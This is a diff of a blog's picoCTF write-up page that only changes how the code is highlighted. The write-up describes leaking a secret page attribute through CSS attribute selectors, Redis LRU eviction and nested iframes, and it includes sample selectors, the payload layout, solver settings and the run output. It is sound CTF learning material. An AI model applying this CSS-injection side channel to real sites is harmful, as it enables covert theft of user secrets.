@@ -25,9 +25,9 @@
 <p>server: bun + redis (512MB, <code>allkeys-lru</code>, <code>maxmemory-samples=5</code>). uploaded files live in redis with 10-min TTL. <code>/secret</code> renders <code>&lt;body secret="${secret}"&gt;PAYLOAD&lt;/body&gt;</code> where i control PAYLOAD. <code>/flag</code> uses <code>getdel</code> — one guess, 60-second expiry.</p>
 <h2>the idea</h2>
 <p>css attribute selectors can match the secret without js:</p>
-<pre class="codehilite"><code class="language-css">body[secret*=&quot;ab&quot;] #marker_ab { background: url(/paper/SOME_ID) }
-body[secret^=&quot;f&quot;]  #prefix_f  { background: url(/paper/OTHER_ID) }
-</code></pre>
+<div class="codehilite" style="background: #202020"><pre style="line-height: 125%;"><span></span><code><span style="color: #6EBF26; font-weight: bold">body</span><span style="color: #D0D0D0">[</span><span style="color: #6EBF26; font-weight: bold">secret</span><span style="color: #D0D0D0">*=</span><span style="color: #ED9D13">"ab"</span><span style="color: #D0D0D0">]</span><span style="color: #666"> </span><span style="color: #D0D0D0">#</span><span style="color: #71ADFF; text-decoration: underline">marker_ab</span><span style="color: #666"> </span><span style="color: #D0D0D0">{</span><span style="color: #666"> </span><span style="color: #6EBF26; font-weight: bold">background</span><span style="color: #D0D0D0">:</span><span style="color: #666"> </span><span style="color: #2FBCCD">url</span><span style="color: #D0D0D0">(</span><span style="color: #FFA500">/paper/SOME_ID</span><span style="color: #D0D0D0">)</span><span style="color: #666"> </span><span style="color: #D0D0D0">}</span>
+<span style="color: #6EBF26; font-weight: bold">body</span><span style="color: #D0D0D0">[</span><span style="color: #6EBF26; font-weight: bold">secret</span><span style="color: #D0D0D0">^=</span><span style="color: #ED9D13">"f"</span><span style="color: #D0D0D0">]</span><span style="color: #666">  </span><span style="color: #D0D0D0">#</span><span style="color: #71ADFF; text-decoration: underline">prefix_f</span><span style="color: #666">  </span><span style="color: #D0D0D0">{</span><span style="color: #666"> </span><span style="color: #6EBF26; font-weight: bold">background</span><span style="color: #D0D0D0">:</span><span style="color: #666"> </span><span style="color: #2FBCCD">url</span><span style="color: #D0D0D0">(</span><span style="color: #FFA500">/paper/OTHER_ID</span><span style="color: #D0D0D0">)</span><span style="color: #666"> </span><span style="color: #D0D0D0">}</span>
+</code></pre></div>
 
 <p>matching selectors trigger http requests to load background images. non-matching ones don't. but since i can't exfil to external servers, i need to observe which requests chrome made using <em>only</em> the challenge server itself.</p>
 <p>enter redis LRU eviction.</p>
@@ -46,10 +46,10 @@ body[secret^=&quot;f&quot;]  #prefix_f  { background: url(/paper/OTHER_ID) }
 <p>LRU with <code>maxmemory-samples=5</code> is probabilistic — recently-accessed keys can still get unlucky. upload 5 copies of each marker and require 3+ to survive. <span class="katex"><span class="katex-mathml"><math xmlns="http://www.w3.org/1998/Math/MathML"><semantics><mrow><mi>P</mi><mo stretchy="false">(</mo><mtext>false positive</mtext><mo stretchy="false">)</mo><mo>≈</mo><mn>0.15</mn><mi mathvariant="normal">%</mi></mrow><annotation encoding="application/x-tex">P(\text{false positive}) \approx 0.15\%</annotation></semantics></math></span><span class="katex-html" aria-hidden="true"><span class="base"><span class="strut" style="height:1em;vertical-align:-0.25em;"></span><span class="mord mathnormal" style="margin-right:0.1389em;">P</span><span class="mopen">(</span><span class="mord text"><span class="mord">false positive</span></span><span class="mclose">)</span><span class="mspace" style="margin-right:0.2778em;"></span><span class="mrel">≈</span><span class="mspace" style="margin-right:0.2778em;"></span></span><span class="base"><span class="strut" style="height:0.8056em;vertical-align:-0.0556em;"></span><span class="mord">0.15%</span></span></span></span> per bigram while tolerating ~5% per-copy loss.</p>
 <h3>iframe nesting</h3>
 <p>URLAllowlist only permits <code>https://web</code>. can't load external resources, but i can nest iframes within the challenge origin:</p>
-<pre class="codehilite"><code>entry page (/paper/ENTRY_ID)
-  → iframe: wrapper.html
-       → iframe: /secret?payload=&lt;link rel=stylesheet href=/paper/CSS_ID&gt;&lt;i id=bab&gt;&lt;/i&gt;...
-</code></pre>
+<div class="codehilite" style="background: #202020"><pre style="line-height: 125%;"><span></span><code>entry<span style="color: #666"> </span>page<span style="color: #666"> </span>(/paper/ENTRY_ID)
+<span style="color: #666">  </span>→<span style="color: #666"> </span>iframe:<span style="color: #666"> </span>wrapper.html
+<span style="color: #666">       </span>→<span style="color: #666"> </span>iframe:<span style="color: #666"> </span>/secret?payload=<span style="color: #6EBF26; font-weight: bold">&lt;link</span><span style="color: #666"> </span><span style="color: #BBB">rel=</span><span style="color: #ED9D13">stylesheet</span><span style="color: #666"> </span><span style="color: #BBB">href=</span><span style="color: #ED9D13">/paper/CSS_ID</span><span style="color: #6EBF26; font-weight: bold">&gt;&lt;i</span><span style="color: #666"> </span><span style="color: #BBB">id=</span><span style="color: #ED9D13">bab</span><span style="color: #6EBF26; font-weight: bold">&gt;&lt;/i&gt;</span>...
+</code></pre></div>
 
 <p>17 iframes total: 5 for bigram copies, 12 for trigram chunks (350 trigrams per iframe to stay under 8KB payload limit).</p>
 <h3>euler path reconstruction</h3>
@@ -57,45 +57,45 @@ body[secret^=&quot;f&quot;]  #prefix_f  { background: url(/paper/OTHER_ID) }
 <p>multiple valid paths → trigram scoring. each candidate: +10 for each detected trigram, -100 for each absent. correct path scores ~300 (all 30 trigrams match).</p>
 <h3>algebraic edge recovery</h3>
 <p>sometimes i detect 29-30 bigrams instead of 30-31 (LRU noise). instead of brute-forcing:</p>
-<pre class="codehilite"><code class="language-python">bal = {node: out_degree - in_degree for each node}
-# target: bal[prefix] = +1, bal[suffix] = -1, rest = 0
-# nodes needing +adjustment → must be first char of added edge
-# nodes needing -adjustment → must be second char of added edge
-</code></pre>
+<div class="codehilite" style="background: #202020"><pre style="line-height: 125%;"><span></span><code><span style="color: #D0D0D0">bal</span> <span style="color: #D0D0D0">=</span> <span style="color: #D0D0D0">{node:</span> <span style="color: #D0D0D0">out_degree</span> <span style="color: #D0D0D0">-</span> <span style="color: #D0D0D0">in_degree</span> <span style="color: #6EBF26; font-weight: bold">for</span> <span style="color: #D0D0D0">each</span> <span style="color: #D0D0D0">node}</span>
+<span style="color: #ABABAB; font-style: italic"># target: bal[prefix] = +1, bal[suffix] = -1, rest = 0</span>
+<span style="color: #ABABAB; font-style: italic"># nodes needing +adjustment → must be first char of added edge</span>
+<span style="color: #ABABAB; font-style: italic"># nodes needing -adjustment → must be second char of added edge</span>
+</code></pre></div>
 
 <p>typically 1-2 candidate edge sets, computed in microseconds.</p>
 <h2>solve</h2>
-<pre class="codehilite"><code class="language-python">#!/usr/bin/env python3
-MARKER_SIZE = 100    # tiny markers
-FLOOD_COUNT = 4000   # 4000 x 60KB = ~240MB flood
-EVICT_COUNT = 5000   # 5000 x 60KB = ~300MB eviction pressure
-N_COPIES    = 5      # 5 copies per bigram marker
-THRESHOLD   = 3      # require 3/5 to survive
-LRU_GAP     = 10     # 10s gap between markers and flood
-CHROME_WAIT = 15     # 15s for chrome to finish
-</code></pre>
+<div class="codehilite" style="background: #202020"><pre style="line-height: 125%;"><span></span><code><span style="color: #ABABAB; font-style: italic">#!/usr/bin/env python3</span>
+<span style="color: #D0D0D0">MARKER_SIZE</span> <span style="color: #D0D0D0">=</span> <span style="color: #51B2FD">100</span>    <span style="color: #ABABAB; font-style: italic"># tiny markers</span>
+<span style="color: #D0D0D0">FLOOD_COUNT</span> <span style="color: #D0D0D0">=</span> <span style="color: #51B2FD">4000</span>   <span style="color: #ABABAB; font-style: italic"># 4000 x 60KB = ~240MB flood</span>
+<span style="color: #D0D0D0">EVICT_COUNT</span> <span style="color: #D0D0D0">=</span> <span style="color: #51B2FD">5000</span>   <span style="color: #ABABAB; font-style: italic"># 5000 x 60KB = ~300MB eviction pressure</span>
+<span style="color: #D0D0D0">N_COPIES</span>    <span style="color: #D0D0D0">=</span> <span style="color: #51B2FD">5</span>      <span style="color: #ABABAB; font-style: italic"># 5 copies per bigram marker</span>
+<span style="color: #D0D0D0">THRESHOLD</span>   <span style="color: #D0D0D0">=</span> <span style="color: #51B2FD">3</span>      <span style="color: #ABABAB; font-style: italic"># require 3/5 to survive</span>
+<span style="color: #D0D0D0">LRU_GAP</span>     <span style="color: #D0D0D0">=</span> <span style="color: #51B2FD">10</span>     <span style="color: #ABABAB; font-style: italic"># 10s gap between markers and flood</span>
+<span style="color: #D0D0D0">CHROME_WAIT</span> <span style="color: #D0D0D0">=</span> <span style="color: #51B2FD">15</span>     <span style="color: #ABABAB; font-style: italic"># 15s for chrome to finish</span>
+</code></pre></div>
 
 <p>full solver (~430 lines of python with <code>aiohttp</code>). uploads ~15,000 keys, triggers the bot, evicts, checks ~5,500 markers, reconstructs the secret, prints the flag. runs in 40-50 seconds — well within the 60-second TTL.</p>
 <h2>flag</h2>
-<pre class="codehilite"><code>$ python3 solve.py &quot;https://lonely-island.picoctf.net:58305&quot;
+<div class="codehilite" style="background: #202020"><pre style="line-height: 125%;"><span></span><code><span style="color: #D0D0D0">$</span><span style="color: #666"> </span><span style="color: #D0D0D0">python3</span><span style="color: #666"> </span><span style="color: #D0D0D0">solve.py</span><span style="color: #666"> </span><span style="color: #ED9D13">"https://lonely-island.picoctf.net:58305"</span>
 
-[1/9] Uploading 5536 markers (100B each)...
-  5536/5536 OK (2.4s)
+<span style="color: #D0D0D0">[</span><span style="color: #51B2FD">1</span><span style="color: #D0D0D0">/</span><span style="color: #51B2FD">9</span><span style="color: #D0D0D0">]</span><span style="color: #666"> </span><span style="color: #D0D0D0">Uploading</span><span style="color: #666"> </span><span style="color: #51B2FD">5536</span><span style="color: #666"> </span><span style="color: #D0D0D0">markers</span><span style="color: #666"> </span><span style="color: #D0D0D0">(</span><span style="color: #51B2FD">100</span><span style="color: #D0D0D0">B</span><span style="color: #666"> </span><span style="color: #D0D0D0">each)...</span>
+<span style="color: #666">  </span><span style="color: #51B2FD">5536</span><span style="color: #D0D0D0">/</span><span style="color: #51B2FD">5536</span><span style="color: #666"> </span><span style="color: #D0D0D0">OK</span><span style="color: #666"> </span><span style="color: #D0D0D0">(</span><span style="color: #51B2FD">2.4</span><span style="color: #D0D0D0">s)</span>
 
-[4/9] Triggering bot...
-  visiting!
+<span style="color: #D0D0D0">[</span><span style="color: #51B2FD">4</span><span style="color: #D0D0D0">/</span><span style="color: #51B2FD">9</span><span style="color: #D0D0D0">]</span><span style="color: #666"> </span><span style="color: #D0D0D0">Triggering</span><span style="color: #666"> </span><span style="color: #D0D0D0">bot...</span>
+<span style="color: #666">  </span><span style="color: #D0D0D0">visiting!</span>
 
-[6/9] Checking markers (28s since trigger)...
-  355/5536 alive
-  Bigrams: 30, Trigrams: 169
+<span style="color: #D0D0D0">[</span><span style="color: #51B2FD">6</span><span style="color: #D0D0D0">/</span><span style="color: #51B2FD">9</span><span style="color: #D0D0D0">]</span><span style="color: #666"> </span><span style="color: #D0D0D0">Checking</span><span style="color: #666"> </span><span style="color: #D0D0D0">markers</span><span style="color: #666"> </span><span style="color: #D0D0D0">(</span><span style="color: #51B2FD">28</span><span style="color: #D0D0D0">s</span><span style="color: #666"> </span><span style="color: #D0D0D0">since</span><span style="color: #666"> </span><span style="color: #D0D0D0">trigger)...</span>
+<span style="color: #666">  </span><span style="color: #51B2FD">355</span><span style="color: #D0D0D0">/</span><span style="color: #51B2FD">5536</span><span style="color: #666"> </span><span style="color: #D0D0D0">alive</span>
+<span style="color: #666">  </span><span style="color: #D0D0D0">Bigrams:</span><span style="color: #666"> </span><span style="color: #51B2FD">30</span><span style="color: #D0D0D0">,</span><span style="color: #666"> </span><span style="color: #D0D0D0">Trigrams:</span><span style="color: #666"> </span><span style="color: #51B2FD">169</span>
 
-[7/9] Reconstructing (29s since trigger, 31s left)...
-  pre=4 suf=c +['f1']: 2 paths, top=80
+<span style="color: #D0D0D0">[</span><span style="color: #51B2FD">7</span><span style="color: #D0D0D0">/</span><span style="color: #51B2FD">9</span><span style="color: #D0D0D0">]</span><span style="color: #666"> </span><span style="color: #D0D0D0">Reconstructing</span><span style="color: #666"> </span><span style="color: #D0D0D0">(</span><span style="color: #51B2FD">29</span><span style="color: #D0D0D0">s</span><span style="color: #666"> </span><span style="color: #D0D0D0">since</span><span style="color: #666"> </span><span style="color: #D0D0D0">trigger,</span><span style="color: #666"> </span><span style="color: #51B2FD">31</span><span style="color: #D0D0D0">s</span><span style="color: #666"> </span><span style="color: #D0D0D0">left)...</span>
+<span style="color: #666">  </span><span style="color: #D0D0D0">pre=</span><span style="color: #51B2FD">4</span><span style="color: #666"> </span><span style="color: #D0D0D0">suf=c</span><span style="color: #666"> </span><span style="color: #D0D0D0">+[</span><span style="color: #ED9D13">'f1'</span><span style="color: #D0D0D0">]:</span><span style="color: #666"> </span><span style="color: #51B2FD">2</span><span style="color: #666"> </span><span style="color: #D0D0D0">paths,</span><span style="color: #666"> </span><span style="color: #D0D0D0">top=</span><span style="color: #51B2FD">80</span>
 
-[8/9] Submitting: 47d97442f16b0ff175bd621b23f463ac
+<span style="color: #D0D0D0">[</span><span style="color: #51B2FD">8</span><span style="color: #D0D0D0">/</span><span style="color: #51B2FD">9</span><span style="color: #D0D0D0">]</span><span style="color: #666"> </span><span style="color: #D0D0D0">Submitting:</span><span style="color: #666"> </span><span style="color: #51B2FD">47</span><span style="color: #D0D0D0">d97442f16b0ff175bd621b23f463ac</span>
 
-  picoCTF{i_l1ke_frames_on_my_canvas_953d5fff}
-</code></pre></article><section class='box' id='comments' data-post='5'><noscript>comments need javascript.</noscript></section>
+<span style="color: #666">  </span><span style="color: #D0D0D0">picoCTF{i_l1ke_frames_on_my_canvas_953d5fff}</span>
+</code></pre></div></article><section class='box' id='comments' data-post='5'><noscript>comments need javascript.</noscript></section>
 <footer><hr>this page is best viewed in anything, at any resolution.<br>hand-made, no trackers. js only for the visitor counter and blog comments. &copy; 2026 riverxia &middot; <a href="https://github.com/TogiFerretFerret/Profile-Website">source</a></footer>
 </main>
 </div>
